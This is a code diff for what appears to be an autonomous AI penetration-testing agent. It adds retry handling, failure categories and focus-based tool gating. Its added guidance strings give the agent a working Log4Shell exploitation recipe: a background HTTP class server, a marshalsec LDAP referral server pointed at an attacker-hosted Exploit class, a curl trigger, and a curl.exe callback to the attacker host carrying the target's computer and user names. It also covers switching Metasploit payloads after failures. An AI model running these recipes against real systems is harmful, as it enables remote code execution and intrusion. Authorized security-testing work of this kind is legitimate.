@@ -80,6 +80,9 @@ LOCAL_REPAIR_FAILURE_REASONS = {
     "path_mismatch",
     "local_artifact_path_error",
     "helper_script_error",
+    "invalid_payload_option",
+    "listener_port_conflict",
+    "listener_port_busy",
 }
 
 
@@ -574,9 +577,10 @@ def _focused_control_proof_sequence(primary: dict[str, Any], state: RunState) ->
         focused.extend(
             [
                 "For this Log4j/JNDI focus, LDAP/JNDI lookup proves only the input sink. If lookup is seen but no .class fetch or command callback follows, switch to a reliable helper path such as marshalsec LDAPRefServer instead of continuing a hand-written LDAP server.",
-                "Use X-Lab-Input as a lab-proven sink when present; query q is only a candidate. Run separate managed Kali jobs: HTTP class/OOB server, marshalsec LDAPRefServer pointing at http://<lhost>:<http_port>/#Exploit, then the trigger request.",
+                "Use X-Lab-Input as a lab-proven sink when present; query q and scanner-discovered headers such as User-Agent are candidates. If one sink returns HTTP 200 but no LDAP request, keep the listener alive and try X-Lab-Input before repeating framework payloads.",
+                "Recipe: kali_bash_exec background=true session_id=log4j-http; background=true session_id=log4j-ldap marshalsec -> http://<lhost>:<http_port>/#Exploit; curl trigger; kali_bash_status both jobs for GET /Exploit.class or /l4-...",
                 "Prefer machine-verifiable command primitive payloads such as curl.exe http://<lhost>:<http_port>/l4-%COMPUTERNAME%-%USERNAME%; classify GET /Exploit.class as payload fetch, and GET /l4-... or session output as command proof.",
-                "Metasploit Log4Shell scanner/exploit is a material same-focus alternative when it names a working header sink or can open a session; mirror its discovered sink in the marshalsec/OOB proof if sessions fail.",
+                "Metasploit Log4Shell scanner/exploit is a material same-focus alternative when it names a working header sink or can open a session. If Metasploit says the payload is incompatible, query options and switch to a compatible Java or cmd/generic payload; do not count that local option error as target failure.",
             ]
         )
     elif "cve-2023-46604" in combined or any(token in combined for token in ("activemq", "openwire", "apachemq", "61616")):
@@ -1014,9 +1018,21 @@ def _generic_control_priority_tools(state: RunState) -> list[str]:
         "credential_candidate_query",
     ]
     open_ports = {service.port for service in state.services if service.state == "open"}
-    if open_ports.intersection({445, 5985, 5986, 3389}):
+    if open_ports.intersection({445, 5985, 5986, 3389}) and _focus_allows_windows_access_tools(state):
         tools.extend(["credential_candidate_query", "netexec_protocol_enum", "evil_winrm_connect_check", "xfreerdp_connect_check"])
     return list(dict.fromkeys(tools))
+
+
+def _focus_allows_windows_access_tools(state: RunState) -> bool:
+    focus = state.attack_surface_focus if isinstance(state.attack_surface_focus, dict) else {}
+    if not focus:
+        return True
+    text = json.dumps(focus, ensure_ascii=False, sort_keys=True, default=str).lower()
+    if any(token in text for token in ("cve-2021-44228", "log4j", "log4shell", "jndi", "8080")):
+        return False
+    if any(token in text for token in ("cve-2023-46604", "activemq", "openwire", "61616")):
+        return False
+    return any(token in text for token in ("winrm", "5985", "5986", "smb", "445", "rdp", "3389", "credential", "windows"))
 
 
 def _is_runtime_work_order_deferred(observation: ToolObservation) -> bool:
@@ -1407,6 +1423,10 @@ def _annotate_latest_repairable_path(
     record.last_failure_category = observation.failure_category or ""
     record.last_reason = repair_reason
     record.last_updated_step = state.step_index
+    if record.retry_budget <= 0:
+        record.retry_budget = _path_retry_budget(record.family)
+    if record.remaining_retry_budget <= 0:
+        record.remaining_retry_budget = record.retry_budget
     if repair_reason and repair_reason not in record.failure_reasons:
         record.failure_reasons.append(repair_reason)
     evidence = _evidence_line(output, observation)
@@ -1427,13 +1447,16 @@ def _evidence_line(output: ToolOutput, observation: ToolObservation) -> str:
 
 def _path_guidance(record: AttackPathRecord) -> list[str]:
     if record.status != "exhausted":
-        if record.no_progress_attempts:
+        repairable = any(reason in LOCAL_REPAIR_FAILURE_REASONS for reason in record.failure_reasons)
+        if record.no_progress_attempts or repairable:
             guidance = [
                 "Avoid repeating the same tool arguments.",
                 "Try a different adapter, payload family, service path, or validation method.",
                 "For exploit-framework paths, check session/workspace state, then prefer Kali-initiated remote command output or a target-readable proof file before another similar session payload; use callback/log proof only for blind RCE.",
                 f"Remaining retry budget for this path: {record.remaining_retry_budget}.",
             ]
+            if repairable and not record.no_progress_attempts:
+                guidance[0] = "Repair the local tool/listener/payload configuration and retry this same focus; this did not consume target attack-path budget."
             if "proof_pending" in record.failure_reasons:
                 guidance.insert(1, "A generic command payload was delivered; verify its proof file, callback, or command-output artifact before treating the path as failed.")
             if "payload_delivered_no_session" in record.failure_reasons or "payload_delivery_seen" in record.failure_reasons:
